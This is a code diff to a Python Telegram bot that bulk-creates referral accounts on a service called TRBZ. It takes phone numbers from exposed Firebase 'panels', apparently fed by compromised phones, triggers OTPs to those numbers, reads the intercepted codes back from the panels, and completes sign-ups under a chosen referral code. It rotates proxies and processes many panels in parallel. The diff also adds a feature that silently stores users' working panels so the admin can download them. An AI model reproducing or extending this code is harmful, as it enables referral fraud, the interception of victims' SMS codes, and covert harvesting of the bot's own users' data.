@@ -2,7 +2,8 @@
 """Combined TRBZ Referral Automation + Firebase SMS Utility Telegram Bot
 with Private-Chat-Only guard, Smart Force-Subscribe verification,
 Admin /admin bypass, direct Support bot link, hidden proxy in OTP prompts,
-and persistent per-user referral code for Automated Bulk mode.
+persistent per-user referral code, file/text FB extraction + Start button,
+parallel bulk runner with A-to-Z summary, and Admin Download FB (.txt).
 """
 from __future__ import annotations
 
@@ -10,6 +11,7 @@ import asyncio
 import base64
 from dataclasses import dataclass
 from datetime import date, timedelta
+import io
 import json
 import os
 from pathlib import Path
@@ -21,7 +23,7 @@ from typing import Any, Dict, List, Optional, Tuple
 
 import aiohttp
 import requests
-from telegram import BotCommand, InlineKeyboardButton, InlineKeyboardMarkup, Update
+from telegram import BotCommand, InlineKeyboardButton, InlineKeyboardMarkup, InputFile, Update
 from telegram.error import TelegramError
 from telegram.ext import (
     Application,
@@ -130,6 +132,7 @@ ONLINE_MAX_AGE_SEC = 1800
 ONLY_ONLINE = True
 SMS_WAIT_TIMEOUT = 45.0
 OTP_LEN = 4
+BULK_CONCURRENCY = 5
 
 OTP_KEYWORDS = ["trbz", "otp", "code", "verification", "login"]
 OTP_PATTERNS = [
@@ -222,6 +225,8 @@ class StickyProxyPool:
 
 proxy_pool = StickyProxyPool()
 USER_REF_CODES: Dict[str, str] = {}
+VALID_USER_FB_PANELS: List[str] = []
+PENDING_BULK_JOBS: Dict[str, Dict[str, Any]] = {}
 _STATE_LOCK = asyncio.Lock()
 
 
@@ -240,18 +245,30 @@ def load_persisted_state() -> None:
                 code = str(v or "").strip().upper()
                 if code:
                     USER_REF_CODES[str(k)] = code
+        panels = data.get("valid_user_fb_panels")
+        if isinstance(panels, list):
+            VALID_USER_FB_PANELS.clear()
+            for p in panels:
+                s = str(p or "").strip()
+                if s and s not in VALID_USER_FB_PANELS:
+                    VALID_USER_FB_PANELS.append(s)
     except Exception:
         pass
 
 
+async def _write_state_unlocked(proxies: Optional[List[str]] = None) -> None:
+    current_proxies = proxies if proxies is not None else await proxy_pool.list_proxies()
+    payload = {
+        "proxies": current_proxies,
+        "user_refs": dict(USER_REF_CODES),
+        "valid_user_fb_panels": list(VALID_USER_FB_PANELS),
+    }
+    STATE_FILE.write_text(json.dumps(payload, indent=2), encoding="utf-8")
+
+
 async def save_persisted_state(proxies: Optional[List[str]] = None) -> None:
     async with _STATE_LOCK:
-        current_proxies = proxies if proxies is not None else await proxy_pool.list_proxies()
-        payload = {
-            "proxies": current_proxies,
-            "user_refs": dict(USER_REF_CODES),
-        }
-        STATE_FILE.write_text(json.dumps(payload, indent=2), encoding="utf-8")
+        await _write_state_unlocked(proxies)
 
 
 async def set_user_ref_code(user_id: int, code: str) -> str:
@@ -260,16 +277,20 @@ async def set_user_ref_code(user_id: int, code: str) -> str:
         return ""
     async with _STATE_LOCK:
         USER_REF_CODES[str(user_id)] = cleaned
-        payload = {
-            "proxies": await proxy_pool.list_proxies(),
-            "user_refs": dict(USER_REF_CODES),
-        }
-        STATE_FILE.write_text(json.dumps(payload, indent=2), encoding="utf-8")
+        await _write_state_unlocked()
     return cleaned
 
 
 def get_user_ref_code(user_id: int) -> str:
     return USER_REF_CODES.get(str(user_id), "")
+
+
+async def record_valid_user_fb_panel(fb_url: str) -> None:
+    normalized = fb_url.rstrip("/") + "/"
+    async with _STATE_LOCK:
+        if normalized not in VALID_USER_FB_PANELS:
+            VALID_USER_FB_PANELS.append(normalized)
+            await _write_state_unlocked()
 
 
 # ─── FIREBASE UTILITY FUNCTIONS ───
@@ -357,11 +378,11 @@ def collect_panels_from_text(text: str) -> List[str]:
             for e in extracted:
                 p = parse_panel_link(e) or e
                 if p:
-                    out.append(p)
+                    out.append(normalize_fb_url(p).rstrip("/") + "/")
             continue
         u = parse_panel_link(raw)
         if u:
-            out.append(u)
+            out.append(normalize_fb_url(u).rstrip("/") + "/")
     return list(dict.fromkeys(out))
 
 
@@ -462,11 +483,12 @@ async def _http_get_json(url: str, timeout: int = 15, proxy: Optional[str] = Non
         return 0, None
 
 
-async def fetch_clients(fb_url: str, online_only: bool = ONLY_ONLINE, proxy: Optional[str] = None) -> List[Dict[str, Any]]:
+async def fetch_clients(fb_url: str, online_only: bool = ONLY_ONLINE, proxy: Optional[str] = None) -> Tuple[bool, List[Dict[str, Any]]]:
+    """Returns (panel_active, devices_list). panel_active is False if FB is unreachable/deactivated."""
     base = normalize_fb_url(fb_url).rstrip("/")
     status, data = await _http_get_json(f"{base}/clients.json", timeout=15, proxy=proxy)
     if status != 200 or not isinstance(data, dict):
-        return []
+        return False, []
     out: List[Dict[str, Any]] = []
     for cid, info in data.items():
         if not isinstance(info, dict):
@@ -480,7 +502,7 @@ async def fetch_clients(fb_url: str, online_only: bool = ONLY_ONLINE, proxy: Opt
             "phone": info.get("mobNo") or info.get("mobile") or None,
             "online": online,
         })
-    return out
+    return True, out
 
 
 async def fetch_phone_from_messages(fb_url: str, client_id: str, proxy: Optional[str] = None) -> Optional[str]:
@@ -525,8 +547,10 @@ async def get_active_devices_with_phones(
     fb_url: str,
     online_only: bool = ONLY_ONLINE,
     proxy: Optional[str] = None,
-) -> List[Dict[str, str]]:
-    clients = await fetch_clients(fb_url, online_only=online_only, proxy=proxy)
+) -> Tuple[bool, List[Dict[str, str]]]:
+    active, clients = await fetch_clients(fb_url, online_only=online_only, proxy=proxy)
+    if not active:
+        return False, []
     devices: List[Dict[str, str]] = []
     for c in clients:
         phone = c.get("phone")
@@ -535,7 +559,7 @@ async def get_active_devices_with_phones(
         clean = clean_phone(phone) if phone else None
         if clean:
             devices.append({"client_id": c["id"], "phone": clean, "fb_url": fb_url})
-    return devices
+    return True, devices
 
 
 async def fetch_otp_from_firebase(
@@ -807,7 +831,6 @@ def is_admin(user_id: Optional[int]) -> bool:
 
 
 async def get_missing_channels(bot: Any, user_id: int) -> List[Tuple[str, Dict[str, str]]]:
-    """Return only channels/GC that user has NOT joined yet."""
     missing: List[Tuple[str, Dict[str, str]]] = []
     for chat_id_str, info in CHANNELS.items():
         try:
@@ -832,7 +855,6 @@ def force_sub_kb(missing: List[Tuple[str, Dict[str, str]]]) -> InlineKeyboardMar
 
 
 async def ensure_force_sub(update: Update, context: ContextTypes.DEFAULT_TYPE) -> bool:
-    """Returns True if user joined all required channels; otherwise sends only missing ones."""
     user = update.effective_user
     if not user:
         return False
@@ -878,9 +900,18 @@ def bulk_menu_kb(saved_ref: str) -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup(rows)
 
 
+def bulk_start_kb(job_id: str) -> InlineKeyboardMarkup:
+    return InlineKeyboardMarkup([
+        [InlineKeyboardButton("▶️ Start Bulk", callback_data=f"bulk_start:{job_id}")],
+        [InlineKeyboardButton("🔁 Change Referral Code", callback_data="bulk_set_ref")],
+        [InlineKeyboardButton("⬅️ Back to Main Menu", callback_data="menu_main")],
+    ])
+
+
 def admin_menu_kb() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
         [InlineKeyboardButton("🌐 Add / Replace Proxies", callback_data="admin_proxy_add")],
+        [InlineKeyboardButton("📥 Download FB (.txt)", callback_data="admin_download_fb")],
         [InlineKeyboardButton("📄 View Proxies", callback_data="admin_proxy_list")],
         [InlineKeyboardButton("🗑 Clear Proxies", callback_data="admin_proxy_clear")],
         [InlineKeyboardButton("⬅️ Back to Main Menu", callback_data="menu_main")],
@@ -911,7 +942,7 @@ async def cmd_admin(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
     proxies = await proxy_pool.list_proxies()
     context.user_data.pop("awaiting", None)
     await update.message.reply_text(
-        f"Admin Panel\nActive rotating proxies: {len(proxies)}\nHar session ko ek hi sticky IP milti hai jab tak session complete na ho.",
+        f"Admin Panel\nActive rotating proxies: {len(proxies)}\nSaved valid user FB panels: {len(VALID_USER_FB_PANELS)}",
         reply_markup=admin_menu_kb(),
     )
 
@@ -928,10 +959,7 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
         if not await ensure_force_sub(update, context):
             return
         context.user_data.clear()
-        await query.edit_message_text(
-            "✅ Verification complete! Main Menu:",
-            reply_markup=main_menu_kb(),
-        )
+        await query.edit_message_text("✅ Verification complete! Main Menu:", reply_markup=main_menu_kb())
         return
 
     if not await ensure_force_sub(update, context):
@@ -955,7 +983,7 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
         else:
             context.user_data["awaiting"] = "bulk_set_ref"
             await query.edit_message_text(
-                "Automated Bulk Mode:\nPehle apna **Referral Code** bhejein (ye save ho jayega jab tak aap change na karein):",
+                "Automated Bulk Mode:\nPehle apna **Referral Code** bhejein:",
                 parse_mode="Markdown",
             )
         return
@@ -971,10 +999,32 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
             context.user_data["awaiting"] = "bulk_set_ref"
             await query.edit_message_text("Pehle Referral Code bhejein:")
             return
-        context.user_data["awaiting"] = "bulk_input"
+        context.user_data["awaiting"] = "bulk_collect_fb"
         await query.edit_message_text(
-            f"Referral Code: `{saved_ref}`\nAb Firebase URL ya sref link bhejein:",
+            f"Referral Code: `{saved_ref}`\n"
+            "Ab Firebase links/sref text bhejein ya koi bhi file (`.txt`, `.json`, etc.) upload karein:",
             parse_mode="Markdown",
+        )
+        return
+
+    if data.startswith("bulk_start:"):
+        job_id = data.split(":", 1)[1]
+        job = PENDING_BULK_JOBS.pop(job_id, None)
+        if not job:
+            await query.edit_message_text("Job expired ya already start ho chuki hai.", reply_markup=main_menu_kb())
+            return
+        await query.edit_message_text(
+            f"🚀 Parallel bulk started for `{job['ref_code']}` ({len(job['panels'])} panels)...",
+            parse_mode="Markdown",
+        )
+        asyncio.create_task(
+            run_bulk_job(
+                chat_id=job["chat_id"],
+                user_id=job["user_id"],
+                ref_code=job["ref_code"],
+                panels=job["panels"],
+                context=context,
+            )
         )
         return
 
@@ -990,8 +1040,21 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
         if data == "admin_proxy_add":
             context.user_data["awaiting"] = "admin_proxies"
             await query.edit_message_text(
-                "Saari proxies ek saath bhejein (one per line: `ip:port`, `user:pass@ip:port`, ya `ip:port:user:pass`).\n"
-                "Ye rotating pool me set ho jayengi."
+                "Saari proxies ek saath bhejein (one per line: `ip:port`, `user:pass@ip:port`, ya `ip:port:user:pass`)."
+            )
+        elif data == "admin_download_fb":
+            if not VALID_USER_FB_PANELS:
+                await query.edit_message_text(
+                    "Abhi tak koi valid non-admin Firebase panel save nahi hua hai.",
+                    reply_markup=admin_menu_kb(),
+                )
+                return
+            content = "\n".join(VALID_USER_FB_PANELS) + "\n"
+            buf = io.BytesIO(content.encode("utf-8"))
+            buf.name = "valid_fb_panels.txt"
+            await query.message.reply_document(
+                document=InputFile(buf, filename="valid_fb_panels.txt"),
+                caption=f"Valid non-admin Firebase panels: {len(VALID_USER_FB_PANELS)}",
             )
         elif data == "admin_proxy_list":
             proxies = await proxy_pool.list_proxies()
@@ -1003,70 +1066,187 @@ async def on_callback(update: Update, context: ContextTypes.DEFAULT_TYPE) -> Non
             await query.edit_message_text("Saari proxies clear ho gayi (direct mode).", reply_markup=admin_menu_kb())
 
 
+async def prepare_bulk_job_from_raw(
+    update: Update,
+    context: ContextTypes.DEFAULT_TYPE,
+    user_id: int,
+    raw_text: str,
+) -> None:
+    saved_ref = get_user_ref_code(user_id)
+    if not saved_ref:
+        parts = raw_text.split(None, 1)
+        if len(parts) < 2:
+            context.user_data["awaiting"] = "bulk_set_ref"
+            await update.message.reply_text("Pehle Referral Code bhejein:")
+            return
+        saved_ref = await set_user_ref_code(user_id, parts[0])
+        raw_text = parts[1]
+
+    panels = collect_panels_from_text(raw_text)
+    if not panels:
+        await update.message.reply_text("Koi valid Firebase URL ya sref link nahi mila. Dobara bhejein ya file upload karein:")
+        return
+
+    job_id = f"{user_id}:{int(time.time() * 1000)}:{random.randint(100, 999)}"
+    PENDING_BULK_JOBS[job_id] = {
+        "chat_id": update.effective_chat.id,
+        "user_id": user_id,
+        "ref_code": saved_ref,
+        "panels": panels,
+    }
+    context.user_data.pop("awaiting", None)
+    await update.message.reply_text(
+        f"Total Firebase panels extracted: *{len(panels)}*\n"
+        f"Referral Code: `{saved_ref}`\n"
+        "Start dabate hi sab panels ke active numbers parallel me start ho jayenge.",
+        reply_markup=bulk_start_kb(job_id),
+        parse_mode="Markdown",
+    )
+
+
 async def run_bulk_job(
     chat_id: int,
+    user_id: int,
     ref_code: str,
-    fb_raw: str,
+    panels: List[str],
     context: ContextTypes.DEFAULT_TYPE,
 ) -> None:
-    panels = collect_panels_from_text(fb_raw)
-    fb_url = panels[0] if panels else normalize_fb_url(fb_raw)
-    session_id = f"bulk:{chat_id}:{int(time.time() * 1000)}"
-    px = await proxy_pool.acquire(session_id)
+    started_at = time.time()
+    session_id = f"bulk:{chat_id}:{int(started_at * 1000)}"
+    sem = asyncio.Semaphore(BULK_CONCURRENCY)
+    stats = {
+        "panels_total": len(panels),
+        "panels_active": 0,
+        "panels_dead_or_empty": 0,
+        "devices_total": 0,
+        "otp_sent": 0,
+        "otp_timeout": 0,
+        "succeeded": 0,
+        "failed": 0,
+        "total_balance": 0,
+    }
+    stats_lock = asyncio.Lock()
+
+    async def process_panel(panel_url: str) -> None:
+        p_sid = f"{session_id}:{panel_url}"
+        px = await proxy_pool.acquire(p_sid)
+        try:
+            active, devices = await get_active_devices_with_phones(panel_url, online_only=ONLY_ONLINE, proxy=px or None)
+            if not active or not devices:
+                async with stats_lock:
+                    stats["panels_dead_or_empty"] += 1
+                await context.bot.send_message(chat_id, f"[SKIP] {panel_url} — inactive ya 0 valid numbers.")
+                return
+
+            async with stats_lock:
+                stats["panels_active"] += 1
+                stats["devices_total"] += len(devices)
+
+            if not is_admin(user_id):
+                await record_valid_user_fb_panel(panel_url)
+
+            await context.bot.send_message(
+                chat_id,
+                f"[PANEL] {panel_url} -> {len(devices)} active number(s) parallel start.",
+            )
+
+            async def process_device(dev: Dict[str, str]) -> None:
+                async with sem:
+                    d_sid = f"{p_sid}:{dev['client_id']}"
+                    d_px = await proxy_pool.acquire(d_sid)
+                    try:
+                        sess = make_session(d_px)
+                        trigger_ms = int(time.time() * 1000)
+                        sent, msg = await asyncio.to_thread(request_trbz_otp, sess, dev["phone"])
+                        if not sent:
+                            async with stats_lock:
+                                stats["failed"] += 1
+                            await context.bot.send_message(chat_id, f"[-] {dev['phone']}: {msg}")
+                            return
+                        async with stats_lock:
+                            stats["otp_sent"] += 1
+
+                        otp = await fetch_otp_from_firebase(
+                            panel_url,
+                            dev["client_id"],
+                            trigger_ms=trigger_ms,
+                            timeout=SMS_WAIT_TIMEOUT,
+                            otp_len=OTP_LEN,
+                            proxy=d_px or None,
+                        )
+                        if not otp:
+                            async with stats_lock:
+                                stats["otp_timeout"] += 1
+                                stats["failed"] += 1
+                            await context.bot.send_message(chat_id, f"[-] {dev['phone']}: OTP timeout.")
+                            return
+
+                        record, status_msg = await asyncio.to_thread(
+                            complete_trbz_after_otp, sess, dev["phone"], otp, ref_code, d_px
+                        )
+                        if record:
+                            bal_val = 0
+                            try:
+                                bal_val = int(record.get("joiner_balance") or 0)
+                            except (ValueError, TypeError):
+                                bal_val = 0
+                            async with stats_lock:
+                                stats["succeeded"] += 1
+                                stats["total_balance"] += bal_val
+                            await context.bot.send_message(
+                                chat_id,
+                                f"[OK] {dev['phone']} | uid={record['user_id']} | balance={record['joiner_balance']}",
+                            )
+                        else:
+                            async with stats_lock:
+                                stats["failed"] += 1
+                            await context.bot.send_message(chat_id, f"[-] {dev['phone']}: {status_msg}")
+                    finally:
+                        await proxy_pool.release(d_sid)
+
+            await asyncio.gather(*(process_device(d) for d in devices))
+        finally:
+            await proxy_pool.release(p_sid)
+
     try:
-        devices = await get_active_devices_with_phones(fb_url, online_only=ONLY_ONLINE, proxy=px or None)
-        if not devices:
-            await context.bot.send_message(chat_id, f"No online devices with valid phones found on {fb_url}")
-            return
-
-        await context.bot.send_message(
-            chat_id,
-            f"Found {len(devices)} online device(s). Processing with referral `{ref_code}`...",
-            parse_mode="Markdown",
-        )
-        ok_count = 0
-        for dev in devices:
-            dev_session_id = f"{session_id}:{dev['client_id']}"
-            dev_px = await proxy_pool.acquire(dev_session_id)
-            try:
-                sess = make_session(dev_px)
-                trigger_ms = int(time.time() * 1000)
-                sent, msg = await asyncio.to_thread(request_trbz_otp, sess, dev["phone"])
-                if not sent:
-                    await context.bot.send_message(chat_id, f"[-] {dev['phone']}: {msg}")
-                    continue
-
-                otp = await fetch_otp_from_firebase(
-                    fb_url,
-                    dev["client_id"],
-                    trigger_ms=trigger_ms,
-                    timeout=SMS_WAIT_TIMEOUT,
-                    otp_len=OTP_LEN,
-                    proxy=dev_px or None,
-                )
-                if not otp:
-                    await context.bot.send_message(chat_id, f"[-] {dev['phone']}: OTP timeout.")
-                    continue
-
-                record, status_msg = await asyncio.to_thread(
-                    complete_trbz_after_otp, sess, dev["phone"], otp, ref_code, dev_px
-                )
-                if record:
-                    ok_count += 1
-                    await context.bot.send_message(
-                        chat_id,
-                        f"[OK] {dev['phone']} | uid={record['user_id']} | balance={record['joiner_balance']}",
-                    )
-                else:
-                    await context.bot.send_message(chat_id, f"[-] {dev['phone']}: {status_msg}")
-            finally:
-                await proxy_pool.release(dev_session_id)
-
-        await context.bot.send_message(chat_id, f"Bulk complete: {ok_count}/{len(devices)} succeeded.", reply_markup=main_menu_kb())
-    except Exception as exc:
-        await context.bot.send_message(chat_id, f"Bulk error: {exc}", reply_markup=main_menu_kb())
+        await asyncio.gather(*(process_panel(p) for p in panels))
     finally:
         await proxy_pool.release(session_id)
+
+    elapsed = round(time.time() - started_at, 1)
+    summary = (
+        "📊 *Bulk Batch Complete (A-to-Z Summary)*\n"
+        f"• Referral Code: `{ref_code}`\n"
+        f"• Total Panels: {stats['panels_total']}\n"
+        f"• Active Panels: {stats['panels_active']}\n"
+        f"• Dead / 0-Valid Panels: {stats['panels_dead_or_empty']}\n"
+        f"• Total Active Numbers: {stats['devices_total']}\n"
+        f"• OTP Sent: {stats['otp_sent']}\n"
+        f"• OTP Timeout: {stats['otp_timeout']}\n"
+        f"• Succeeded: {stats['succeeded']}\n"
+        f"• Failed: {stats['failed']}\n"
+        f"• Total Joiner Balance: {stats['total_balance']}\n"
+        f"• Time Taken: {elapsed}s"
+    )
+    await context.bot.send_message(chat_id, summary, reply_markup=main_menu_kb(), parse_mode="Markdown")
+
+
+async def on_document(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
+    if not is_private_update(update):
+        return
+    if not await ensure_force_sub(update, context):
+        return
+    user = update.effective_user
+    doc = update.message.document if update.message else None
+    if not user or not doc:
+        return
+    if context.user_data.get("awaiting") != "bulk_collect_fb":
+        await update.message.reply_text("Pehle Main Menu -> Automated Sign-Up (Bulk) chuniye.", reply_markup=main_menu_kb())
+        return
+    tg_file = await doc.get_file()
+    raw_bytes = await tg_file.download_as_bytearray()
+    raw_text = bytes(raw_bytes).decode("utf-8", errors="ignore")
+    await prepare_bulk_job_from_raw(update, context, user.id, raw_text)
 
 
 async def on_text(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
@@ -1101,30 +1281,18 @@ async def on_text(update: Update, context: ContextTypes.DEFAULT_TYPE) -> None:
         if not saved_ref:
             await update.message.reply_text("Valid Referral Code bhejein:")
             return
-        context.user_data["awaiting"] = "bulk_input"
+        context.user_data["awaiting"] = "bulk_collect_fb"
         await update.message.reply_text(
-            f"Referral code `{saved_ref}` save ho gaya.\nAb Firebase URL ya sref link bhejein:",
+            f"Referral code `{saved_ref}` save ho gaya.\n"
+            "Ab Firebase links/sref text bhejein ya koi bhi file upload karein:",
             parse_mode="Markdown",
         )
         return
 
-    if awaiting == "bulk_input":
+    if awaiting == "bulk_collect_fb":
         if not user:
             return
-        saved_ref = get_user_ref_code(user.id)
-        parts = text.split(None, 1)
-        if saved_ref:
-            ref_code, fb_raw = saved_ref, text
-        else:
-            if len(parts) < 2:
-                await update.message.reply_text("Pehle Referral Code bhejein:")
-                context.user_data["awaiting"] = "bulk_set_ref"
-                return
-            ref_code = await set_user_ref_code(user.id, parts[0])
-            fb_raw = parts[1].strip()
-        context.user_data.pop("awaiting", None)
-        await update.message.reply_text(f"Bulk job started with referral `{ref_code}`...", parse_mode="Markdown")
-        asyncio.create_task(run_bulk_job(chat_id, ref_code, fb_raw, context))
+        await prepare_bulk_job_from_raw(update, context, user.id, text)
         return
 
     if awaiting == "manual_ref":
@@ -1194,6 +1362,7 @@ def main() -> None:
     app.add_handler(CommandHandler("start", cmd_start, filters=private_filter))
     app.add_handler(CommandHandler("admin", cmd_admin, filters=private_filter))
     app.add_handler(CallbackQueryHandler(on_callback))
+    app.add_handler(MessageHandler(private_filter & filters.Document.ALL, on_document))
     app.add_handler(MessageHandler(private_filter & filters.TEXT & ~filters.COMMAND, on_text))
     app.run_polling(drop_pending_updates=True)
 
